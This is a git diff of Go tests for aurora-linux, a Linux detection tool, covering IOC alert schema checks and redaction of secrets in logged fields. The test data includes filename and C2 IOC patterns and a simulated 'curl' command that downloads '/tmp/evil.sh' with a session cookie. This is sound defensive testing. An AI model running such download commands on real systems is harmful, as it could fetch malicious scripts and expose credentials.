@@ -12,6 +12,7 @@ import (
 
 	"github.com/Nextron-Labs/aurora-linux/lib/enrichment"
 	"github.com/Nextron-Labs/aurora-linux/lib/logging"
+	"github.com/Nextron-Labs/aurora-linux/lib/logging/alerttest"
 	"github.com/Nextron-Labs/aurora-linux/lib/provider"
 	log "github.com/sirupsen/logrus"
 )
@@ -339,7 +340,57 @@ func (e *testEvent) Value(fieldname string) enrichment.DataValue {
 }
 func (e *testEvent) ForEach(fn func(key string, value string)) { e.fields.ForEach(fn) }
 
-func TestSanitizeFieldForLoggingRedactsSensitiveKeys(t *testing.T) {
+// redactedValue is the value an alert shows for an event field.
+func redactedValue(key, value string) string {
+	return redactedFields(&testEvent{fields: enrichment.DataFieldsMap{key: enrichment.NewStringValue(value)}})[key]
+}
+
+func TestIOCAlertsMatchTheSchema(t *testing.T) {
+	dir := t.TempDir()
+	write := func(name, body string) string {
+		p := filepath.Join(dir, name)
+		if err := os.WriteFile(p, []byte(body), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		return p
+	}
+	logger, out := alerttest.NewLogger()
+	c := New(Config{
+		FilenameIOCPath: write("filename-iocs.txt", `(?i)/evil\.sh;85;/opt/`),
+		C2IOCPath:       write("c2-iocs.txt", "evil.example.com;70"),
+		Logger:          logger,
+	})
+	if err := c.Initialize(); err != nil {
+		t.Fatal(err)
+	}
+	for _, f := range []map[string]string{
+		{"CommandLine": "curl -b sid=SECRET -o /tmp/evil.sh https://example.com"},
+		{"DestinationHostname": "evil.example.com", "DestinationPort": "443"},
+	} {
+		fields := enrichment.DataFieldsMap{}
+		for k, v := range f {
+			fields.AddField(k, v)
+		}
+		if err := c.HandleEvent(&testEvent{ts: time.Unix(1700000000, 0).UTC(), fields: fields}); err != nil {
+			t.Fatal(err)
+		}
+	}
+	alerts := alerttest.Decode(t, out.String())
+	if len(alerts) != 2 {
+		t.Fatalf("got %d alerts, want 2", len(alerts))
+	}
+	const cmdline = "curl -b [REDACTED] -o /tmp/evil.sh https://example.com"
+	if alerts[0]["ioc_value"] != cmdline || alerts[0]["CommandLine"] != cmdline {
+		t.Errorf("ioc_value = %v, CommandLine = %v", alerts[0]["ioc_value"], alerts[0]["CommandLine"])
+	}
+	for _, a := range alerts {
+		if a["alert_type"] != "ioc" {
+			t.Errorf("alert_type = %v", a["alert_type"])
+		}
+	}
+}
+
+func TestAlertFieldsRedactsSensitiveKeys(t *testing.T) {
 	sensitiveKeys := []string{
 		"password", "db_password", "ApiPassword",
 		"token", "auth_token", "BearerToken",
@@ -348,14 +399,14 @@ func TestSanitizeFieldForLoggingRedactsSensitiveKeys(t *testing.T) {
 		"passwd",
 	}
 	for _, key := range sensitiveKeys {
-		got := sanitizeFieldForLogging(key, "sensitive-value")
+		got := redactedValue(key, "sensitive-value")
 		if got != "[REDACTED]" {
-			t.Fatalf("sanitizeFieldForLogging(%q, ...) = %q, want [REDACTED]", key, got)
+			t.Fatalf("redactedValue(%q, ...) = %q, want [REDACTED]", key, got)
 		}
 	}
 }
 
-func TestSanitizeFieldForLoggingPreservesNonSensitive(t *testing.T) {
+func TestAlertFieldsPreservesNonSensitive(t *testing.T) {
 	nonSensitive := []struct {
 		key, value string
 	}{
@@ -365,14 +416,14 @@ func TestSanitizeFieldForLoggingPreservesNonSensitive(t *testing.T) {
 		{"ProcessId", "1234"},
 	}
 	for _, tc := range nonSensitive {
-		got := sanitizeFieldForLogging(tc.key, tc.value)
+		got := redactedValue(tc.key, tc.value)
 		if got != tc.value {
-			t.Fatalf("sanitizeFieldForLogging(%q, %q) = %q, want unchanged", tc.key, tc.value, got)
+			t.Fatalf("redactedValue(%q, %q) = %q, want unchanged", tc.key, tc.value, got)
 		}
 	}
 }
 
-func TestSanitizeFieldForLoggingRedactsCommandLineSecrets(t *testing.T) {
+func TestAlertFieldsRedactsCommandLineSecrets(t *testing.T) {
 	tests := []struct {
 		name         string
 		input        string
@@ -398,6 +449,12 @@ func TestSanitizeFieldForLoggingRedactsCommandLineSecrets(t *testing.T) {
 			mustExist:    []string{"[REDACTED]"},
 		},
 		{
+			name:         "curl_credentials_and_cookie",
+			input:        `curl -u bob:hunter2 -b sid=c00kie https://example.com`,
+			mustNotExist: []string{"hunter2", "c00kie"},
+			mustExist:    []string{"[REDACTED]", "https://example.com"},
+		},
+		{
 			name:      "no_secrets",
 			input:     `ls -la /tmp`,
 			mustExist: []string{"ls -la /tmp"},
@@ -406,7 +463,7 @@ func TestSanitizeFieldForLoggingRedactsCommandLineSecrets(t *testing.T) {
 
 	for _, tc := range tests {
 		t.Run(tc.name, func(t *testing.T) {
-			got := sanitizeFieldForLogging("CommandLine", tc.input)
+			got := redactedValue("CommandLine", tc.input)
 			for _, blocked := range tc.mustNotExist {
 				if strings.Contains(got, blocked) {
 					t.Fatalf("output %q still contains secret %q", got, blocked)
